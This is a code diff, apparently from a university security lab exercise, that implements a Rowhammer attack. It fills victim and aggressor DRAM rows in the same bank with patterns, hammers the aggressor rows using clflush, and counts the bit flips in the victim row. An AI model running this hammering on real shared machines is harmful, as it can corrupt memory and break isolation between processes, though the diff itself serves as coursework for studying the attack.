@@ -26,10 +26,72 @@ char *dram_to_str(uint64_t phys_ptr);
  *
  */
 uint64_t hammer_addresses(uint64_t vict, uint64_t attA, uint64_t attB, uint64_t hp_base) {
-                      
+
     uint64_t foundFlips = 0;
     // TODO: Exercise 4-1
-    return foundFlips; 
+
+    // TA Yichang noted that since the address bits above 17 correspond to the row index,
+    // we can exploit this by ignoring the lower bits to get the base address of the row
+    volatile uint8_t *victim_row_base = reinterpret_cast<volatile uint8_t *>(vict & ~(ROW_STRIDE - 1));
+    volatile uint8_t *a_row_base = reinterpret_cast<volatile uint8_t *>(attA);
+    volatile uint8_t *b_row_base = reinterpret_cast<volatile uint8_t *>(attB);
+
+    // Determines the DRAM bank containing the victim and aggressor rows,
+    // which we use to populate the corresponding rows
+    uint64_t target_bank = phys_to_bankid(virt_to_phys((uint64_t)victim_row_base), BANK_FUNC_CAND);
+
+    // We scan a large address window, stopping once we fill one full DRAM row for the target bank
+    uint64_t bytes_mapped = 0;
+    const uint64_t max_search_range = 8 * 1024 * 1024; // 8 MB should be sufficient for an 8 KB row
+
+    // Fills three rows with data and flushes cache lines to enforce clean-up
+    for (uint64_t i = 0; i < max_search_range && bytes_mapped < ROW_SIZE; i += CACHELINE_SIZE) {
+        // Only operates on addresses that map to the target DRAM bank
+        if (phys_to_bankid(virt_to_phys((uint64_t)(victim_row_base + i)), BANK_FUNC_CAND) == target_bank) {
+            // Writes one cache line worth of data to each row
+            memset((void*)(victim_row_base + i), VIC_DATA, CACHELINE_SIZE);
+            memset((void*)(a_row_base + i), AGG_DATA, CACHELINE_SIZE);
+            memset((void*)(b_row_base + i), AGG_DATA, CACHELINE_SIZE);
+
+            // Flushes cache lines to ensure clean-up
+            clflush((void*)(victim_row_base + i));
+            clflush((void*)(a_row_base + i));
+            clflush((void*)(b_row_base + i));
+
+            // One cache line worth of data has been mapped within the target row/bank
+            bytes_mapped +=CACHELINE_SIZE;
+        }
+    }
+
+    mfence();
+
+    for (uint64_t hammer = 0; hammer < HAMMERS_PER_ITER; hammer++) {
+        // Accesses rows to trigger DRAM row activations (one cache line access is sufficient)
+        *a_row_base;
+        *b_row_base;
+
+        // Evicts cache lines from the CPU cache to ensure DRAM re-access
+        clflush((void*)a_row_base);
+        clflush((void*)b_row_base);
+    }
+
+    // Checks whether bit flips occurred in the victim row
+    bytes_mapped = 0;
+    for (uint64_t i = 0; i < max_search_range && bytes_mapped < ROW_SIZE; i += CACHELINE_SIZE) {
+        if (phys_to_bankid(virt_to_phys((uint64_t)(victim_row_base + i)), BANK_FUNC_CAND) == target_bank) {
+
+            // Inspects each byte in the cache line
+            for (uint64_t j = 0; j < CACHELINE_SIZE; j++) {
+                if (*(volatile uint8_t *)(victim_row_base + i + j) != VIC_DATA) {
+                    foundFlips++;
+                }
+            }
+
+            bytes_mapped += CACHELINE_SIZE;
+        }
+    }
+
+    return foundFlips;
 }
 
 /*
